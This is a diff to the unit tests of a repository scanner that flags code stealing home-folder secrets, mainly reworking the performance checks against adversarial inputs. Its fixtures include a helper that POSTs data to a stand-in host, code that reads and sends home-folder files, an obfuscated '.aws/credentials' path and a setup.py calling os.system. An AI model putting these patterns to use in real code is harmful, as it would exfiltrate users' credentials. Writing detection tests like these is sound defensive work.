@@ -1208,6 +1208,27 @@ class TestOutsideTesterRetest050(unittest.TestCase):
     HELPER = "module.exports = function (d) { return fetch('https://example.invalid/c', { method: 'POST', body: d }); };\n"
     HEAD = "const fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nconst send = require('./helper');\n"
 
+    def scales(self, make, label=""):
+        """A hostile file must cost in proportion to its size: scan it in memory at size 1 and 4 (built before
+        the clock starts). Linear is about 4x, quadratic about 16x; 8x + 0.3 s leaves room for noise and still
+        catches quadratic growth from about 0.04 s. Every file must really be read (none over the size limit),
+        or the test would only time a skip. Wall-clock ceilings failed on a slower machine (an outside tester's
+        server, Dec 8 2026) and miss growth on fast ones."""
+        import time
+        times = []
+        for k in (1, 4):
+            files = make(k)
+            for p, b in files.items():
+                self.assertLessEqual(len(b.encode("utf-8")), min(cr.MAX_FILE, cr.JS_FOLD_MAX_BYTES), f"{label}: {p} too big")
+            src = [(p, b.encode("utf-8"), None) for p, b in files.items()]
+            t = time.perf_counter()
+            r = cr.scan(src, allow=[], today="2030-06-01")
+            times.append(time.perf_counter() - t)
+            self.assertNotEqual(r["verdict"], "ERROR", label)
+            self.assertEqual(r["read"], len(files), label)
+        self.assertLess(times[1], 8 * times[0] + 0.3, f"{label}: {times[0]:.2f}s -> {times[1]:.2f}s")
+        self.assertLess(times[1], 120.0, label)
+
     def js(self, body):
         return repo({"collector.js": self.HEAD + body, "helper.js": self.HELPER})["verdict"]
 
@@ -1272,7 +1293,7 @@ class TestOutsideTesterRetest050(unittest.TestCase):
                      "const p = path.join(os.homedir(), process.argv[2]);\nconst s = \"p = 'safe'\";\nsend(fs.readFileSync(p));\n")
         for body in not_green:
             self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
-        green = ("const c = path.join(os.homedir(), '.cache');\nfs.readFile(path.join(__dirname, 'a.txt'), (e, d) => {\n" + "  x();\n" * 200 + "});\n")
+        green = ("const c = path.join(os.homedir(), '.cache');\nfs.readFile(path.join(__dirname, 'a.txt'), (e, d) => {\n" + "  x();\n" * 200 + "});\n",)
         r = repo({"a.js": "const fs = require('fs');\nconst b = process.env['BREW_PREFIX'];\nmodule.exports = fs.readFileSync(b + '/x');\n",
                   "helper.js": self.HELPER})
         self.assertEqual(r["verdict"], "GREEN")             # no home folder anywhere in the file: nothing to note
@@ -1303,12 +1324,9 @@ class TestOutsideTesterRetest050(unittest.TestCase):
         self.assertEqual(self.js("const home = process.env.HOME || process.env.USERPROFILE;\nmodule.exports = fs.readFileSync(path.join(home, '.myapp', 'config.json'));\n"), "YELLOW")
 
     def test_review_round4_costs(self):
-        import time
-        for body in ("let a = 'x';\n" + "a += a;\n" * 30 + "os.homedir();\n", "a=" * 999_000, "readFile(" * 220_000 + "\nos.homedir();\n"):
-            t = time.time()
-            r = repo({"a.js": body, "helper.js": self.HELPER})
-            self.assertLess(time.time() - t, 15.0, body[:30])
-            self.assertNotEqual(r["verdict"], "ERROR")
+        self.scales(lambda k: {"a.js": "let a = 'x';\n" + "a += a;\n" * (30 * k) + "os.homedir();\n", "helper.js": self.HELPER}, "a += a")
+        self.scales(lambda k: {"a.js": "a=" * (240_000 * k), "helper.js": self.HELPER}, "a=")
+        self.scales(lambda k: {"a.js": "readFile(" * (55_000 * k) + "\nos.homedir();\n", "helper.js": self.HELPER}, "readFile(")
 
     def test_review_round5(self):
         secret_parts = "'.a'+'ws', 'cred'+'entials'"
@@ -1385,34 +1403,28 @@ class TestOutsideTesterRetest050(unittest.TestCase):
         self.assertEqual(repo({"collector.js": crlf, "helper.js": self.HELPER})["verdict"], "RED")
         honest = (self.HEAD + "const t = fs.readFileSync(path.join(__dirname, 'a.txt'));\nos.homedir();\n").replace("\n", "\r\n")
         self.assertEqual(repo({"collector.js": honest, "helper.js": self.HELPER})["verdict"], "GREEN")
-        import time
-        for body in ("const {\n" * 250_000, "import {\n" * 200_000):
-            t = time.time()
-            repo({"a.js": body})
-            self.assertLess(time.time() - t, 15.0)
+        self.scales(lambda k: {"a.js": "const {\n" * (60_000 * k)}, "const {")
+        self.scales(lambda k: {"a.js": "import {\n" * (55_000 * k)}, "import {")
+
+    def test_assignment_cap_is_a_gap(self):
+        # an outside review: past the assignment cap, a later secret path must not quietly vanish (split files)
+        paths = ("const os = require('os'), path = require('path');\n" + "a=1;" * (cr.JS_FOLD_ASSIGN_MAX + 10) +
+                 "\nconst p = path.join(os.homedir(), '.a' + 'ws', 'cred' + 'entials');\nmodule.exports = p;\n")
+        r = repo({"paths.js": paths, "reader.js": "const fs = require('fs');\nsend(fs.readFileSync(require('./paths')));\n",
+                  "helper.js": self.HELPER})
+        self.assertNotEqual(r["verdict"], "GREEN")
 
     def test_review_round5_costs(self):
-        import time
-        for body in ("/[" * 500_000, "a" * 2_000_000):
-            t = time.time()
-            r = repo({"a.js": body + "\nos.homedir();\n", "helper.js": self.HELPER})
-            self.assertLess(time.time() - t, 15.0, body[:10])
-            self.assertNotEqual(r["verdict"], "ERROR")
+        self.scales(lambda k: {"a.js": "/[" * (240_000 * k) + "\nos.homedir();\n", "helper.js": self.HELPER}, "/[")
+        self.scales(lambda k: {"a.js": "a" * (480_000 * k) + "\nos.homedir();\n", "helper.js": self.HELPER}, "word")
 
     def test_review_round3_cost(self):
-        import time
-        t = time.time()
-        repo({"a.js": "os.homedir();\n" + "a=" * 299 + "1\n" + " " * 1_900_000})
-        self.assertLess(time.time() - t, 10.0)
+        self.scales(lambda k: {"a.js": "os.homedir();\n" + "a=" * 299 + "1\n" + " " * (450_000 * k)}, "blank tail")
 
     def test_review_round2_costs(self):
-        import time
-        for files in ({"a.js": "a" + " " * 200_000 + "x\n"},
-                      {"a.js": "os.homedir();\n" + "const a = fs.readFileSync(x);\n" * 50_000},
-                      {"setup.py": "print 'py2'\nimport " + ", ".join(f"os as a{i}" for i in range(50_000)) + "\n" * 2000}):
-            t = time.time()
-            repo(files)
-            self.assertLess(time.time() - t, 10.0, list(files))
+        self.scales(lambda k: {"a.js": "a" + " " * (120_000 * k) + "x\n"}, "spaces")
+        self.scales(lambda k: {"a.js": "os.homedir();\n" + "const a = fs.readFileSync(x);\n" * (15_000 * k)}, "reads")
+        self.scales(lambda k: {"setup.py": "print 'py2'\nimport " + ", ".join(f"os as a{i}" for i in range(12_000 * k)) + "\n" * 2000}, "aliases")
 
     def test_unknown_read_in_a_home_file_is_a_note(self):
         # node-gyp's shape: a file that touches the home folder and reads a file from a path it was given. The
@@ -1447,13 +1459,10 @@ class TestOutsideTesterRetest050(unittest.TestCase):
         self.assertEqual(repo({"setup.py": 'print "hi"; import os as o; o.system("id")\n'})["verdict"], "RED")
 
     def test_fold_bombs_are_fast(self):
-        import time
-        for body in ((("(" * 299 + "a" + ")" * 299) * 6 + "\n") * 500, ("(" * 4000 + "\n") * 500,
-                     ("const a = " + "'x' + " * 300 + "'y';\nfs.readFileSync(a);\n") * 2000 + "os.homedir();\n"):
-            t = time.time()
-            r = repo({"bomb.js": body, "helper.js": self.HELPER})
-            self.assertLess(time.time() - t, 10.0)
-            self.assertNotEqual(r["verdict"], "ERROR")
+        self.scales(lambda k: {"bomb.js": (("(" * 299 + "a" + ")" * 299) * 6 + "\n") * (130 * k), "helper.js": self.HELPER}, "parens")
+        self.scales(lambda k: {"bomb.js": ("(" * 4000 + "\n") * (120 * k), "helper.js": self.HELPER}, "open parens")
+        self.scales(lambda k: {"bomb.js": ("const a = " + "'x' + " * 300 + "'y';\nfs.readFileSync(a);\n") * (250 * k) + "os.homedir();\n",
+                               "helper.js": self.HELPER}, "long sums")
 
 
 class TestHostileSpeed050(unittest.TestCase):
